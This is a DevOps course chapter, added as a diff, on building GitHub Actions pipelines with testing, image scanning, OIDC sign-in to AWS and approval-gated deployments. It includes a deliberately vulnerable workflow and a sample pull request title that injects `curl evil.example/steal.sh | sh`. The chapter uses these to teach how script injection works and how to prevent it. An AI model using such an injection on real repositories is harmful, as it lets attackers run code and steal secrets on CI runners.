@@ -1,0 +1,593 @@
+---
+title: "Building pipelines with GitHub Actions"
+summary: "Workflows, jobs, runners, caching, secrets, OIDC sign-in to AWS, environments and approvals; a build, test, scan, push and deploy pipeline; GitLab CI and Jenkins compared."
+prerequisites: [m-delivery, dv-git-workflows, dv-docker-practice, dv-aws-compute-storage]
+estimated_minutes: 210
+status: resources-verified
+---
+
+By the end of this chapter you will write GitHub Actions workflows from scratch, check them before pushing, and build a complete pipeline for the visits service: test on every pull request, build and scan the image, push it to a registry, deploy to staging, check it works, and deploy to production after an approval, signing in to AWS without any stored keys. <Ref to="m-delivery" /> explained what a deployment pipeline is and why; this chapter builds one. At the end you will see the same ideas in GitLab CI and Jenkins.
+
+## Setting up
+
+You need a GitHub account (free) and a repository to experiment in. Make a new folder `~/devops-course/visits-ci`, copy in `app.py`, `test_app.py` and the multi-stage `Dockerfile` from <Ref to="dv-docker-practice" />, and make it a Git repository:
+
+```text
+visits-ci/
+  app.py
+  test_app.py
+  Dockerfile
+  .github/
+    workflows/
+      ci.yml          (written below)
+```
+
+Create an empty repository called `visits-ci` on GitHub and push to it, as in <Ref to="dv-git-workflows" />.
+
+You also need **actionlint**, a checker for workflow files that catches most mistakes before you push. It is a single program; one easy way to install it is with pip, in the virtual environment from the AWS chapters or any other:
+
+```bash
+pip install actionlint-py
+actionlint --version | head -1
+```
+
+```text
+1.7.12
+```
+
+## The pieces of GitHub Actions
+
+**GitHub Actions** runs workflows: YAML files in `.github/workflows/` in your repository. The vocabulary:
+
+- An **event** starts a workflow: a push, a pull request, a schedule, a manual button press (`workflow_dispatch`), a release, and many more. The `on:` key lists them.
+- A workflow contains jobs. Jobs run in parallel unless one needs another.
+- Each job runs on a **CI runner**: a fresh virtual machine (GitHub-hosted, such as `ubuntu-latest`, used and thrown away) or a machine you run yourself (**self-hosted**).
+- A job is a list of steps, run in order on the same runner, sharing its files. A step either runs shell commands (`run:`) or uses an action (`uses:`): a reusable piece published in a repository, such as `actions/checkout`, which clones your code.
+
+The first workflow runs the tests on every pull request and on every push to `main`. Save it as `.github/workflows/ci.yml`:
+
+```yaml
+name: ci
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+
+permissions:
+  contents: read
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-python@v7
+        with:
+          python-version: "3.13"
+      - name: Run the tests
+        run: python -m unittest -v
+```
+
+Line by line: `actions/checkout@v7` clones the repository onto the runner (`@v7` picks the version). `actions/setup-python@v7` installs Python 3.13; `with:` passes inputs to an action. The last step runs the tests; if any command fails (exits with a non-zero code), the step, the job and the workflow fail. `permissions: contents: read` limits what the workflow’s automatic token can do to reading the code: least privilege, as everywhere.
+
+Check it, and run the same tests on your computer, exactly as the runner will:
+
+```bash
+actionlint .github/workflows/ci.yml && echo "workflow ok"
+python3 -m unittest -v
+```
+
+```text
+workflow ok
+test_counts_up (test_app.CountTest.test_counts_up) ... ok
+
+----------------------------------------------------------------------
+Ran 1 test in 0.000s
+
+OK
+```
+
+Commit and push. On GitHub, the **Actions** tab shows the run, each job and each step’s log. Open a pull request and the result appears on it as a check; with a branch protection rule (<Ref to="dv-git-workflows" />) requiring the check, nothing can merge while the tests fail. The GitHub CLI shows the same from the terminal: `gh run list`, and `gh run watch` to follow a run live.
+
+## What actionlint catches
+
+Workflow mistakes are otherwise only found after pushing, which is slow. Save this deliberately broken workflow as `.github/workflows/broken.yml`:
+
+```yaml
+name: broken
+
+on:
+  pull_request:
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: python -m unittest -v
+
+  report:
+    needs: tests
+    runs-on: ubuntu-latest
+    steps:
+      - name: Say which pull request
+        run: echo "Checked ${{ github.event.pull_request.title }}"
+```
+
+```bash
+actionlint -no-color .github/workflows/broken.yml
+```
+
+```text
+.github/workflows/broken.yml:13:3: job "report" needs job "tests" which does not exist in this workflow [job-needs]
+   |
+13 |   report:
+   |   ^~~~~~~
+.github/workflows/broken.yml:18:32: "github.event.pull_request.title" is potentially untrusted. avoid using it directly in inline scripts. instead, pass it through an environment variable. see https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks for more details [expression]
+   |
+18 |         run: echo "Checked ${{ github.event.pull_request.title }}"
+   |                                ^~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+```
+
+The first is a typo. The second is a real security hole called **script injection**. `${{ … }}` is an **expression**: GitHub replaces it with its value *before* the shell runs, so whatever the pull request title says becomes part of the script. A title such as `x"; curl evil.example/steal.sh | sh; echo "` would run the attacker’s commands on your runner, with your secrets. The fix is to pass untrusted values through an environment variable, which the shell treats as data:
+
+```yaml
+      - name: Say which pull request
+        env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: echo "Checked $TITLE"
+```
+
+Delete `broken.yml` when you are done. Running actionlint (and `shellcheck`, which it uses for `run:` scripts if installed) in a pre-commit hook or as the first step of the pipeline catches these early.
+
+## Expressions, contexts and conditions
+
+Expressions read contexts: `github` (the event, the branch in `github.ref`, the commit in `github.sha`), `env`, `vars` (configuration variables), `secrets`, `matrix`, `needs` (outputs of earlier jobs), `inputs` and more. They also make conditions: `if: github.ref == 'refs/heads/main'` runs a step or job only for pushes to `main`. Functions such as `success()`, `failure()` and `always()` decide whether to run after an earlier failure; `if: failure()` on a notification step reports broken builds.
+
+Inside `run:` scripts, GitHub also sets ordinary environment variables (`GITHUB_SHA`, `GITHUB_REF`, `RUNNER_OS`), which are safe to use directly.
+
+## A complete pipeline
+
+Now the real thing. The pipeline for the visits service:
+
+```text
+pull request:  test (3.12, 3.13) ──► build and scan
+push to main:  test ──► build, scan, push ──► deploy staging ──► deploy production
+                                                 (smoke test)       (approval, smoke test)
+```
+
+It deploys to ECS on Fargate, as built in <Ref to="dv-aws-compute-storage" />, but the shape is the same for Kubernetes (where the deploy step would update an image tag in the GitOps repository, <Ref to="dv-gitops" />) or any other target. Save as `.github/workflows/pipeline.yml`:
+
+```yaml
+name: pipeline
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+
+permissions:
+  contents: read
+
+concurrency:
+  group: pipeline-${{ github.ref }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+
+env:
+  AWS_REGION: eu-west-2
+  IMAGE: 123456789012.dkr.ecr.eu-west-2.amazonaws.com/visits
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        python: ["3.12", "3.13"]
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-python@v7
+        with:
+          python-version: ${{ matrix.python }}
+      - run: python -m unittest -v
+
+  build:
+    needs: test
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: actions/checkout@v7
+      - uses: docker/setup-buildx-action@v4
+      - name: Build the image
+        uses: docker/build-push-action@v7
+        with:
+          context: .
+          load: true
+          tags: ${{ env.IMAGE }}:${{ github.sha }}
+          cache-from: type=gha
+          cache-to: type=gha,mode=max
+      - name: Scan for known vulnerabilities
+        uses: aquasecurity/trivy-action@v0.36.0
+        with:
+          image-ref: ${{ env.IMAGE }}:${{ github.sha }}
+          severity: CRITICAL,HIGH
+          ignore-unfixed: true
+          exit-code: "1"
+      - name: Sign in to AWS
+        if: github.ref == 'refs/heads/main'
+        uses: aws-actions/configure-aws-credentials@v6
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/visits-ci-push
+          aws-region: ${{ env.AWS_REGION }}
+      - name: Push to ECR
+        if: github.ref == 'refs/heads/main'
+        run: |
+          aws ecr get-login-password | docker login --username AWS --password-stdin "${IMAGE%%/*}"
+          docker push "$IMAGE:$GITHUB_SHA"
+
+  deploy-staging:
+    if: github.ref == 'refs/heads/main'
+    needs: build
+    uses: ./.github/workflows/deploy.yml
+    with:
+      environment: staging
+      cluster: shop-staging
+      image: 123456789012.dkr.ecr.eu-west-2.amazonaws.com/visits:${{ github.sha }}
+      url: https://staging.shop.example
+    permissions:
+      contents: read
+      id-token: write
+
+  deploy-production:
+    needs: deploy-staging
+    uses: ./.github/workflows/deploy.yml
+    with:
+      environment: production
+      cluster: shop-production
+      image: 123456789012.dkr.ecr.eu-west-2.amazonaws.com/visits:${{ github.sha }}
+      url: https://shop.example
+    permissions:
+      contents: read
+      id-token: write
+```
+
+What each part does:
+
+- **The concurrency setting**: only one run per branch at a time. For pull requests, a new push cancels the older run (no point testing an outdated commit); for `main`, runs queue, so two deployments never overlap.
+- **A build matrix**: `strategy.matrix` runs the test job once per Python version, in parallel. Matrices are how you test several versions, operating systems or configurations with one job definition.
+- **The needs key** chains the jobs, so nothing is built until the tests pass, and nothing deploys until the image is built and scanned.
+- **Build once, deploy the same image everywhere.** The image is tagged with the commit (`github.sha`), built once, and that exact image goes to staging and then production. Rebuilding for production would ship something untested.
+- **Caching**: `cache-from` and `cache-to` with `type=gha` keep Docker’s build cache between runs in GitHub’s cache, so unchanged layers are not rebuilt. Other tools have their own caching (`actions/setup-python` with `cache: pip`, or `actions/cache` for any folder).
+- **The scan** fails the job if the image has critical or high-severity vulnerabilities that have a fix available. Scanning before pushing means vulnerable images never reach the registry.
+- **Pull requests** run the tests, the build and the scan, but the `if:` conditions skip signing in and pushing. Code from a pull request, which may come from anyone, never gets cloud credentials.
+
+### Signing in to AWS without keys: OIDC
+
+The job never holds an AWS access key. Instead, `id-token: write` lets the job ask GitHub for a short-lived **OIDC token**, a signed statement saying “this is a run of repository YOUR-NAME/visits-ci, on branch main”. AWS is set up to trust GitHub’s tokens, and the `configure-aws-credentials` action swaps the token for temporary credentials for a role. Nothing secret is stored anywhere, and the credentials expire within the hour.
+
+On the AWS side (made once, with Terraform), you add GitHub as an **identity provider** in IAM and give the role a trust policy that names exactly which repository and branch may use it. Save as `trust-github.json` (replace YOUR-NAME):
+
+```json
+{
+  "Version": "2012-10-17",
+  "Statement": [
+    {
+      "Effect": "Allow",
+      "Principal": {
+        "Federated": "arn:aws:iam::123456789012:oidc-provider/token.actions.githubusercontent.com"
+      },
+      "Action": "sts:AssumeRoleWithWebIdentity",
+      "Condition": {
+        "StringEquals": {
+          "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+          "token.actions.githubusercontent.com:sub": "repo:YOUR-NAME/visits-ci:ref:refs/heads/main"
+        }
+      }
+    }
+  ]
+}
+```
+
+The `sub` (subject) condition is the important line: only runs on `main` of that repository can assume the role. Forget it, and *any* repository on GitHub could. For deployment roles, the subject can name an environment instead: `repo:YOUR-NAME/visits-ci:environment:production`, so only jobs that passed the production environment’s approval get production credentials. The push role’s permissions allow only pushing to the one ECR repository. Azure (workload identity federation) and Google Cloud (Workload Identity Federation) work the same way.
+
+### A reusable deploy workflow with environments
+
+Staging and production deploy the same way with different values, so the steps live in one **reusable workflow**, called with `uses:` and `with:` like an action. Save as `.github/workflows/deploy.yml`:
+
+```yaml
+name: deploy
+
+on:
+  workflow_call:
+    inputs:
+      environment:
+        type: string
+        required: true
+      cluster:
+        type: string
+        required: true
+      image:
+        type: string
+        required: true
+      url:
+        type: string
+        required: true
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment:
+      name: ${{ inputs.environment }}
+      url: ${{ inputs.url }}
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: aws-actions/configure-aws-credentials@v6
+        with:
+          role-to-assume: ${{ vars.DEPLOY_ROLE_ARN }}
+          aws-region: eu-west-2
+      - name: Deploy the new image
+        env:
+          CLUSTER: ${{ inputs.cluster }}
+          IMAGE: ${{ inputs.image }}
+        run: |
+          aws ecs describe-task-definition --task-definition visits \
+            --query taskDefinition > task.json
+          jq --arg image "$IMAGE" \
+            '.containerDefinitions[0].image = $image
+             | del(.taskDefinitionArn, .revision, .status, .requiresAttributes,
+                   .compatibilities, .registeredAt, .registeredBy)' \
+            task.json > new-task.json
+          ARN=$(aws ecs register-task-definition --cli-input-json file://new-task.json \
+            --query taskDefinition.taskDefinitionArn --output text)
+          aws ecs update-service --cluster "$CLUSTER" --service visits \
+            --task-definition "$ARN" > /dev/null
+          aws ecs wait services-stable --cluster "$CLUSTER" --services visits
+      - name: Smoke test
+        env:
+          URL: ${{ inputs.url }}
+        run: curl --fail --retry 5 --retry-delay 5 "$URL/health"
+```
+
+The deploy step copies the current task definition, swaps in the new image with `jq` (a command-line JSON tool), registers it as a new revision, points the service at it, and waits until ECS reports the rolling update finished. The **smoke test** then checks the deployed service answers; if it does not, the job fails and production is never reached.
+
+The `environment:` key is what makes approvals work. A GitHub **environment** (repository Settings, Environments) holds:
+
+- **Protection rules**: *required reviewers* (named people must approve before the job starts), a *wait timer*, and which branches may deploy to it.
+- **Environment secrets and variables**, available only to jobs using that environment. `vars.DEPLOY_ROLE_ARN` is a variable set separately in `staging` and `production`, so each gets its own role. (Configuration variables are for non-secret values; anything secret goes in secrets, which GitHub hides in logs.)
+- A **deployment history**, with the `url` shown as a link.
+
+Give `production` required reviewers, and the pipeline stops after staging with a “Review deployments” button; the deploy runs when a reviewer approves. That is continuous delivery: every merge *can* go to production, and a person decides when. Remove the reviewers, and every green merge deploys automatically: continuous deployment.
+
+Check both files:
+
+```bash
+actionlint .github/workflows/pipeline.yml .github/workflows/deploy.yml && echo "pipeline ok"
+```
+
+```text
+pipeline ok
+```
+
+## Keeping the pipeline secure and fast
+
+A pipeline holds the keys to production, so it is a favourite target (the cloud security chapter later in the course returns to this).
+
+- **Least privilege for the token**: set `permissions:` at the top to `contents: read` and grant more only to jobs that need it, as above.
+- **Pin third-party actions.** `@v7` is a tag its owner can move to different code. For actions not published by GitHub or your own organisation, pin the full commit SHA (`uses: owner/action@3b1f…`, with the version in a comment), and let **Dependabot** propose updates. In 2025, a popular action’s tags were changed to steal secrets from thousands of repositories; SHA-pinned users were not affected.
+- **No secrets for pull requests from forks.** GitHub withholds secrets from `pull_request` runs triggered by forks; never work around this with `pull_request_target` and a checkout of the fork’s code.
+- **Short-lived credentials** (OIDC) instead of stored keys, scoped per environment.
+- **Supply-chain evidence**: generate a software bill of materials (**SBOM**) listing what is in the image, and sign images (with Sigstore’s cosign, or GitHub’s artifact attestations) so the cluster can refuse unsigned ones.
+
+And fast, because slow pipelines get skipped:
+
+- Run independent jobs in parallel; put the quickest checks first so failures arrive in a minute.
+- Cache dependencies and Docker layers.
+- Use `paths:` filters so a change to documentation does not rebuild everything.
+- Aim for under 10 minutes from push to green.
+
+Useful extras: `workflow_dispatch` for a manual “Run workflow” button with inputs; `schedule` with cron syntax for nightly jobs such as drift checks (<Ref to="dv-terraform" />); artifacts (`actions/upload-artifact`) to keep files such as test reports or a Terraform plan between jobs; and **job outputs** to pass small values to later jobs.
+
+<Walkthrough name="dv-pipelines-run" />
+
+## GitLab CI and Jenkins
+
+The same ideas exist everywhere. **GitLab CI** reads `.gitlab-ci.yml`; jobs belong to **stages** that run in order:
+
+```yaml
+stages: [test, build, deploy]
+
+test:
+  stage: test
+  image: python:3.13-slim
+  script:
+    - python -m unittest -v
+
+build:
+  stage: build
+  image: docker:28
+  services: [docker:28-dind]
+  script:
+    - docker build -t "$CI_REGISTRY_IMAGE:$CI_COMMIT_SHA" .
+    - docker login -u "$CI_REGISTRY_USER" -p "$CI_REGISTRY_PASSWORD" "$CI_REGISTRY"
+    - docker push "$CI_REGISTRY_IMAGE:$CI_COMMIT_SHA"
+  rules:
+    - if: $CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH
+
+deploy-production:
+  stage: deploy
+  environment: production
+  when: manual
+  script:
+    - ./deploy.sh "$CI_REGISTRY_IMAGE:$CI_COMMIT_SHA"
+  rules:
+    - if: $CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH
+```
+
+Each job runs in a container `image:`; `rules:` play the role of `if:`; `when: manual` makes a button; GitLab has environments, a built-in registry and OIDC (`id_tokens:`) too. Runners are GitLab’s name for runners as well.
+
+**Jenkins** is the older, self-hosted automation server, still common in large companies. Pipelines are written in a `Jenkinsfile` in Groovy:
+
+```text
+pipeline {
+  agent any
+  stages {
+    stage('Test')  { steps { sh 'python3 -m unittest -v' } }
+    stage('Build') { steps { sh 'docker build -t visits:${GIT_COMMIT} .' } }
+    stage('Deploy to production') {
+      when { branch 'main' }
+      input { message 'Deploy to production?' }
+      steps { sh './deploy.sh visits:${GIT_COMMIT}' }
+    }
+  }
+}
+```
+
+Jenkins is endlessly flexible through plugins, but you run, secure and upgrade the server and its plugins yourself. New projects usually choose the CI built into their Git host.
+
+| | GitHub Actions | GitLab CI | Jenkins |
+|---|---|---|---|
+| File | `.github/workflows/*.yml` | `.gitlab-ci.yml` | `Jenkinsfile` |
+| Unit of work | Job of steps | Job in a stage | Stage of steps |
+| Ordering | `needs` | Stages, `needs` | Order in the file |
+| Reuse | Actions, reusable workflows | `include`, components | Shared libraries |
+| Approvals | Environments with reviewers | `when: manual`, protected environments | `input` |
+| Hosting | GitHub or self-hosted runners | GitLab or self-hosted runners | Self-hosted |
+
+## Common mistakes
+
+- **Untrusted values in `run:` scripts** through `${{ }}`. Pass them as environment variables.
+- **Long-lived cloud keys as secrets.** Use OIDC with a tight `sub` condition.
+- **An OIDC trust policy without a `sub` condition**, which lets any GitHub repository assume the role.
+- **Default token permissions.** Set `permissions: contents: read` and add only what each job needs.
+- **Rebuilding the image for each environment.** Build once, deploy the same image by tag or digest.
+- **Deploying without checking.** Add a smoke test after each deployment and stop if it fails.
+- **Unpinned third-party actions.** Pin to a commit SHA and update with Dependabot.
+- **A 40-minute pipeline.** People stop waiting for it and merge anyway; cache and parallelise.
+
+## Practice
+
+**1. (warm-up)** Name the four levels of a GitHub Actions run, from biggest to smallest.
+
+<Solution>
+
+Workflow, job, step, and (inside a step) the action or shell commands it runs. Jobs run on runners.
+
+</Solution>
+
+**2. (warm-up)** How do you make job `deploy` wait for job `build`?
+
+<Solution>
+
+Add `needs: build` to the `deploy` job.
+
+</Solution>
+
+**3. (warm-up)** What does `strategy.matrix` do?
+
+<Solution>
+
+Runs the same job several times in parallel, once for each combination of the listed values, such as Python versions or operating systems.
+
+</Solution>
+
+**4. (standard)** Rewrite this step so it is safe: `run: echo "Branch: ${{ github.head_ref }}"`.
+
+<Solution>
+
+```text
+- env:
+    BRANCH: ${{ github.head_ref }}
+  run: echo "Branch: $BRANCH"
+```
+
+The branch name of a pull request is chosen by its author, so it must reach the shell as data, not as part of the script.
+
+</Solution>
+
+**5. (standard)** Why does the pipeline tag the image with `github.sha` and deploy that same tag to staging and production?
+
+<Solution>
+
+So production runs exactly the image that was tested in staging. The commit SHA ties the image to the code it came from. Rebuilding for each environment could produce a different image (new base image, new dependencies) that was never tested.
+
+</Solution>
+
+**6. (standard)** Write the `sub` condition for a role that only the `production` environment of repository `acme/shop` may assume.
+
+<Solution>
+
+In the trust policy’s `StringEquals` block:
+
+```text
+"token.actions.githubusercontent.com:sub":
+  "repo:acme/shop:environment:production"
+```
+
+</Solution>
+
+**7. (standard)** Pull requests from forks fail at “Sign in to AWS”. A colleague suggests switching the trigger to `pull_request_target`. Why is that dangerous, and what should happen instead?
+
+<Solution>
+
+`pull_request_target` runs with the base repository’s secrets and permissions; if it checks out and runs the fork’s code, any stranger can run code with your credentials. Pull requests should not need cloud credentials at all: test, build and scan without them, and sign in only for pushes to `main`, as the pipeline does with its `if:` conditions.
+
+</Solution>
+
+**8. (standard)** How do you make production deployments wait for a person’s approval in GitHub Actions?
+
+<Solution>
+
+Create a `production` environment with required reviewers, and give the deploy job `environment: production`. The job pauses until a reviewer approves it.
+
+</Solution>
+
+**9. (standard)** The pipeline takes 25 minutes. Suggest four ways to speed it up.
+
+<Solution>
+
+Cache dependencies and Docker layers (`cache-from: type=gha`); run independent jobs in parallel instead of in a chain; run fast checks (lint, unit tests) first and slow ones (end-to-end) only when they pass; use `paths:` filters to skip work for unrelated changes; split slow test suites across a matrix; use larger runners for heavy builds.
+
+</Solution>
+
+**10. (stretch)** Change the pipeline to deploy to Kubernetes through GitOps (<Ref to="dv-gitops" />) instead of ECS. What changes, and what stays the same?
+
+<Solution>
+
+Test, build, scan and push stay the same. Instead of calling the cloud API, the deploy job updates the image tag in the GitOps repository: for staging, commit the new tag to `overlays/staging/kustomization.yaml` (using a token or GitHub App allowed to push to that repository); for production, open a pull request changing the production overlay, which a person reviews and merges. Argo CD then applies each change. The pipeline no longer needs cluster credentials at all; the smoke test can wait for Argo CD to report the application healthy.
+
+</Solution>
+
+**11. (stretch)** Describe how an attacker could steal production credentials from a poorly written pipeline, and the defences that stop each step.
+
+<Solution>
+
+Ways in: a malicious pull request title or branch name injected into a `run:` script (defence: environment variables, actionlint); a `pull_request_target` workflow running fork code (defence: never check out untrusted code there); a compromised third-party action (defence: pin by SHA, review updates, minimal permissions); stolen long-lived keys from secrets or logs (defence: OIDC, no stored keys). Limit the damage: per-environment roles with a `sub` condition naming the environment, required reviewers on production, least-privilege token permissions, and audit logs in CloudTrail.
+
+</Solution>
+
+<Exercises />
+
+## Summary
+
+- **GitHub Actions** runs workflows on events; workflows have jobs on **CI runners**; jobs have steps that run commands or use actions.
+- Check workflows locally with **actionlint**, and run the same commands locally that the runner will.
+- **Expressions** (`${{ }}`) read contexts and make conditions. Never put untrusted values directly in scripts (**script injection**); pass them as environment variables.
+- A good pipeline: test (with a **build matrix**), build once, scan, push, deploy to staging, smoke test, then production after approval, with concurrency control and caching.
+- Sign in to clouds with **OIDC**: short-lived credentials, a trust policy with a tight `sub` condition, no stored keys.
+- **Environments** hold protection rules (required reviewers), per-environment secrets and variables, and deployment history. **Reusable workflows** avoid repeating deploy steps.
+- Secure the pipeline: minimal token permissions, SHA-pinned third-party actions, no secrets for forks, SBOMs and signing.
+- GitLab CI (stages, `rules`, `when: manual`) and Jenkins (`Jenkinsfile`, `input`) express the same ideas.
+
+## Go deeper
+
+- [Understanding GitHub Actions](https://docs.github.com/en/actions/get-started/understand-github-actions), GitHub. Workflows, events, jobs, runners and actions.
+- [Workflow syntax for GitHub Actions](https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax), GitHub. Every key in a workflow file.
+- [Secure use reference](https://docs.github.com/en/actions/reference/security/secure-use), GitHub. Script injection, token permissions, pinning actions and secrets.
+- [Configuring OpenID Connect in Amazon Web Services](https://docs.github.com/en/actions/how-tos/secure-your-work/security-harden-deployments/oidc-in-aws), GitHub. Setting up the identity provider and role trust for OIDC.
+- [Managing environments for deployment](https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments), GitHub. Required reviewers, wait timers, branch rules and environment secrets.
+- [actionlint](https://github.com/rhysd/actionlint), rhysd. The workflow checker used in this chapter, with the list of its checks.
+- [GitLab CI/CD YAML syntax reference](https://docs.gitlab.com/ci/yaml/), GitLab. The keys of `.gitlab-ci.yml`.
